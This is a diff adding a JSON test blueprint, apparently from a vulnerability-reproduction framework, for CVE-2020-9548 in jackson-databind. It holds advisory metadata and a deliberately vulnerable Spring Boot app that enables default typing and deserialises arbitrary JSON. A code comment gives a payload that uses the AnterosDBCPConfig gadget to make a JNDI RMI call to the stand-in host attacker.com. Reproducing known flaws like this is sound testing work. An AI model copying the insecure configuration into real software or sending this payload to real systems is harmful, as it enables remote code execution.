@@ -1,0 +1,100 @@
+{
+  "blueprint_id": "b01e3ceb-332d-45a5-b84f-26a84d95ca95",
+  "name": "Jackson Databind Polymorphic Deserialization via AnterosDBCPConfig",
+  "description": "Remote Code Execution vulnerability in jackson-databind when using polymorphic type handling (enableDefaultTyping or @JsonTypeInfo). Allows attackers to instantiate br.com.anteros.dbcp.AnterosDBCPConfig class during deserialization, which can be chained to achieve RCE via JNDI lookup.",
+  "package_name": "com.fasterxml.jackson.core:jackson-databind",
+  "package_version": "2.9.10.3",
+  "cve_ids": ["CVE-2020-9548"],
+  "author": "FORGE Manual Testing",
+  "created_at": "2026-02-05T12:00:00",
+  "tags": ["remote-code-execution", "deserialization", "jndi-injection", "jackson", "polymorphic-typing", "anteros-core"],
+  "metadata": {
+    "ghsa_id": "GHSA-p43x-xfjf-5jhr",
+    "cwe_ids": ["CWE-502", "CWE-74"],
+    "vulnerability_type": "Polymorphic Deserialization RCE via JNDI Injection",
+    "classification": "APPLICATION_LEVEL",
+    "framework_info": {
+      "detected_type": "spring-boot",
+      "forced_type": "spring-boot"
+    },
+    "enhanced_metadata": {
+      "framework_type": "spring-boot",
+      "requires_spring_boot": true,
+      "servlet_container": "tomcat"
+    },
+    "osv_data": {
+      "id": "CVE-2020-9548",
+      "summary": "FasterXML jackson-databind 2.x before 2.9.10.4 mishandles the interaction between serialization gadgets and typing, related to br.com.anteros.dbcp.AnterosDBCPConfig (aka anteros-core)",
+      "details": "FasterXML jackson-databind 2.x before 2.9.10.4 mishandles the interaction between serialization gadgets and typing, related to br.com.anteros.dbcp.AnterosDBCPConfig (aka anteros-core).",
+      "published": "2020-03-02T04:15:11.077Z",
+      "modified": "2026-02-05T11:20:17.709878Z",
+      "affected_versions": "[,2.6.7.4), [2.7.0,2.7.9.7), [2.8.0,2.8.11.6), [2.9.0,2.9.10.4)",
+      "fixed_versions": "2.9.10.4, 2.8.11.6, 2.7.9.7, 2.6.7.4",
+      "severity": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+      "cvss_score": 9.8
+    },
+    "vulnerable_functions": [
+      {
+        "class": "com.fasterxml.jackson.databind.deser.BeanDeserializerFactory",
+        "function": "createBeanDeserializer",
+        "role": "Deserialization pipeline entry point where SubTypeValidator blocklist is checked. The fix adds AnterosDBCPConfig to DEFAULT_NO_DESER_CLASS_NAMES in SubTypeValidator, which is invoked from createBeanDeserializer(). In the vulnerable version, this method allows the gadget type through without blocking it.",
+        "tenant_count": 853,
+        "exercised_by": "Exploit Tests 3 and 5 — sending AnterosDBCPConfig type in JSON triggers createBeanDeserializer() to resolve the gadget class. JNDI timeout confirms the code path executes without blocking."
+      },
+      {
+        "class": "com.fasterxml.jackson.databind.ObjectMapper",
+        "function": "enableDefaultTyping",
+        "role": "Configuration method that enables polymorphic type handling, allowing attacker-controlled type information in JSON. This is the prerequisite that makes the createBeanDeserializer() vulnerability exploitable.",
+        "tenant_count": 650,
+        "exercised_by": "Exploit Test 1 — verifies enableDefaultTyping() is active. VulnApplication.java explicitly calls mapper.enableDefaultTyping() to enable the attack vector."
+      }
+    ],
+    "github_context": {
+      "fix_commit": "https://github.com/FasterXML/jackson-databind/commit/9f4e97019fb0dd836533d0b6198c88787e235ae2",
+      "issue_url": "https://github.com/FasterXML/jackson-databind/issues/2634",
+      "blocked_gadgets": [
+        "br.com.anteros.dbcp.AnterosDBCPConfig"
+      ],
+      "fix_description": "Adds AnterosDBCPConfig (plus 2 other gadgets) to DEFAULT_NO_DESER_CLASS_NAMES blocklist in SubTypeValidator.java. This blocklist is checked during BeanDeserializerFactory.createBeanDeserializer() when resolving polymorphic types."
+    }
+  },
+  "code_snippets": {
+    "VulnApplication.java": "package com.vuln;\n\nimport org.springframework.boot.SpringApplication;\nimport org.springframework.boot.autoconfigure.SpringBootApplication;\nimport org.springframework.context.annotation.Bean;\nimport com.fasterxml.jackson.databind.ObjectMapper;\n\n/**\n * Spring Boot application demonstrating CVE-2020-9548\n * Jackson Databind Polymorphic Deserialization via AnterosDBCPConfig\n */\n@SpringBootApplication\npublic class VulnApplication {\n    \n    public static void main(String[] args) {\n        SpringApplication.run(VulnApplication.class, args);\n        System.out.println(\"[VULN] Jackson Databind RCE Demo Started\");\n        System.out.println(\"[VULN] Package: jackson-databind 2.9.10.3\");\n        System.out.println(\"[VULN] CVE-2020-9548: Polymorphic Deserialization via AnterosDBCPConfig\");\n        System.out.println(\"[VULN] DANGEROUS: enableDefaultTyping() is enabled!\");\n        System.out.println(\"[VULN] Endpoints:\");\n        System.out.println(\"[VULN]   GET  / - Health check\");\n        System.out.println(\"[VULN]   GET  /api/health - API health\");\n        System.out.println(\"[VULN]   POST /vulnerable/deserialize - Deserialize arbitrary JSON (VULNERABLE)\");\n    }\n    \n    /**\n     * VULNERABLE: ObjectMapper with enableDefaultTyping()\n     * This allows polymorphic deserialization attacks\n     */\n    @Bean\n    public ObjectMapper objectMapper() {\n        ObjectMapper mapper = new ObjectMapper();\n        // VULNERABLE CONFIGURATION!\n        // enableDefaultTyping() allows attackers to specify types in JSON\n        // Combined with gadget classes like AnterosDBCPConfig, this enables RCE\n        mapper.enableDefaultTyping();\n        System.out.println(\"[VULN] WARNING: ObjectMapper configured with enableDefaultTyping() - vulnerable to CVE-2020-9548\");\n        return mapper;\n    }\n}",
+    "VulnerableController.java": "package com.vuln;\n\nimport org.springframework.web.bind.annotation.*;\nimport org.springframework.http.ResponseEntity;\nimport org.springframework.http.MediaType;\nimport com.fasterxml.jackson.databind.ObjectMapper;\nimport com.fasterxml.jackson.databind.JsonNode;\n\n/**\n * Controller exposing CVE-2020-9548 vulnerability\n * Polymorphic deserialization with enableDefaultTyping() allows RCE\n */\n@RestController\npublic class VulnerableController {\n    \n    private final ObjectMapper objectMapper;\n    \n    public VulnerableController(ObjectMapper objectMapper) {\n        this.objectMapper = objectMapper;\n        System.out.println(\"[VULN] VulnerableController initialized with unsafe ObjectMapper\");\n    }\n    \n    @GetMapping(\"/\")\n    public ResponseEntity<String> health() {\n        return ResponseEntity.ok(\"Jackson Databind RCE Demo - CVE-2020-9548 - enableDefaultTyping() ENABLED\");\n    }\n    \n    @GetMapping(\"/api/health\")\n    public ResponseEntity<String> apiHealth() {\n        return ResponseEntity.ok(\"{\\\"status\\\":\\\"healthy\\\",\\\"cve\\\":\\\"CVE-2020-9548\\\",\\\"vulnerable\\\":true,\\\"config\\\":\\\"enableDefaultTyping()\\\"}\");\n    }\n    \n    /**\n     * VULNERABLE: Accepts arbitrary JSON and deserializes using ObjectMapper with enableDefaultTyping()\n     * CVE-2020-9548: Attacker can specify type as AnterosDBCPConfig to trigger JNDI lookup\n     * \n     * Exploitation payload:\n     * [\"br.com.anteros.dbcp.AnterosDBCPConfig\", {\"metricRegistry\": \"rmi://attacker.com:1099/Exploit\"}]\n     */\n    @PostMapping(value = \"/vulnerable/deserialize\", \n                 consumes = MediaType.APPLICATION_JSON_VALUE,\n                 produces = MediaType.APPLICATION_JSON_VALUE)\n    public ResponseEntity<String> deserialize(@RequestBody String json) {\n        try {\n            System.out.println(\"[VULN] Received deserialization request\");\n            System.out.println(\"[VULN] Payload: \" + json.substring(0, Math.min(500, json.length())));\n            \n            // VULNERABLE: Deserialize with enableDefaultTyping()\n            // This allows attacker to specify arbitrary types in JSON\n            Object obj = objectMapper.readValue(json, Object.class);\n            \n            System.out.println(\"[VULN] Deserialized object type: \" + obj.getClass().getName());\n            \n            if (obj != null) {\n                return ResponseEntity.ok(\"{\\\"success\\\":true,\\\"type\\\":\\\"\" + obj.getClass().getName() + \"\\\",\\\"message\\\":\\\"Deserialization completed\\\"}\");\n            } else {\n                return ResponseEntity.ok(\"{\\\"success\\\":true,\\\"type\\\":\\\"null\\\",\\\"message\\\":\\\"Deserialization returned null\\\"}\");\n            }\n            \n        } catch (Exception e) {\n            System.err.println(\"[VULN] Deserialization error: \" + e.getClass().getName() + \": \" + e.getMessage());\n            e.printStackTrace();\n            \n            // Check if this is a blacklist error (vulnerability is patched)\n            String errorMsg = e.getMessage() != null ? e.getMessage() : \"Unknown error\";\n            if (errorMsg.contains(\"Illegal type\") || errorMsg.contains(\"not allowed\") || errorMsg.contains(\"blocked\")) {\n                return ResponseEntity.status(403)\n                    .body(\"{\\\"error\\\":\\\"blocked\\\",\\\"message\\\":\\\"Type was blocked by Jackson blacklist - vulnerability may be patched\\\",\\\"details\\\":\\\"\" + errorMsg.replace(\"\\\"\", \"'\") + \"\\\"}\");\n            }\n            \n            // JNDI connection errors indicate successful exploitation attempt\n            if (errorMsg.contains(\"JNDI\") || errorMsg.contains(\"javax.naming\") || errorMsg.contains(\"rmi://\") || errorMsg.contains(\"ldap://\")) {\n                return ResponseEntity.status(500)\n                    .body(\"{\\\"error\\\":\\\"jndi_triggered\\\",\\\"cve\\\":\\\"CVE-2020-9548\\\",\\\"message\\\":\\\"JNDI lookup was attempted - vulnerability confirmed!\\\",\\\"details\\\":\\\"\" + errorMsg.replace(\"\\\"\", \"'\") + \"\\\"}\");\n            }\n            \n            // Database connection errors from AnterosDBCPConfig indicate gadget instantiation\n            if (errorMsg.contains(\"Anteros\") || errorMsg.contains(\"DBCP\") || errorMsg.contains(\"DataSource\") || errorMsg.contains(\"Connection\")) {\n                return ResponseEntity.status(500)\n                    .body(\"{\\\"error\\\":\\\"gadget_triggered\\\",\\\"cve\\\":\\\"CVE-2020-9548\\\",\\\"message\\\":\\\"AnterosDBCPConfig gadget instantiated - vulnerability confirmed!\\\",\\\"details\\\":\\\"\" + errorMsg.replace(\"\\\"\", \"'\") + \"\\\"}\");\n            }\n            \n            return ResponseEntity.status(500)\n                .body(\"{\\\"error\\\":\\\"\" + e.getClass().getSimpleName() + \"\\\",\\\"message\\\":\\\"\" + errorMsg.replace(\"\\\"\", \"'\").substring(0, Math.min(200, errorMsg.length())) + \"\\\"}\");\n        }\n    }\n    \n    /**\n     * Endpoint to check ObjectMapper configuration\n     */\n    @GetMapping(\"/config\")\n    public ResponseEntity<String> checkConfig() {\n        try {\n            // Test if enableDefaultTyping is active by checking if we can deserialize with type info\n            String testJson = \"[\\\"java.util.ArrayList\\\",[]]\"; \n            Object result = objectMapper.readValue(testJson, Object.class);\n            return ResponseEntity.ok(\"{\\\"defaultTypingEnabled\\\":true,\\\"resultType\\\":\\\"\" + result.getClass().getName() + \"\\\",\\\"vulnerable\\\":true}\");\n        } catch (Exception e) {\n            return ResponseEntity.ok(\"{\\\"defaultTypingEnabled\\\":false,\\\"error\\\":\\\"\" + e.getMessage() + \"\\\",\\\"vulnerable\\\":false}\");\n        }\n    }\n}"
+  },
+  "endpoint_metadata": [
+    {
+      "path": "/",
+      "method": "GET",
+      "consumes": [],
+      "produces": ["text/plain"],
+      "description": "Health check endpoint"
+    },
+    {
+      "path": "/api/health",
+      "method": "GET",
+      "consumes": [],
+      "produces": ["application/json"],
+      "description": "API health check"
+    },
+    {
+      "path": "/vulnerable/deserialize",
+      "method": "POST",
+      "consumes": ["application/json"],
+      "produces": ["application/json"],
+      "description": "Vulnerable deserialization endpoint - CVE-2020-9548"
+    },
+    {
+      "path": "/config",
+      "method": "GET",
+      "consumes": [],
+      "produces": ["application/json"],
+      "description": "Check ObjectMapper configuration"
+    }
+  ],
+  "version": 1,
+  "cvss_score": 9.8,
+  "severity_level": "CRITICAL",
+  "attack_vector": "NETWORK",
+  "attack_complexity": "LOW"
+}
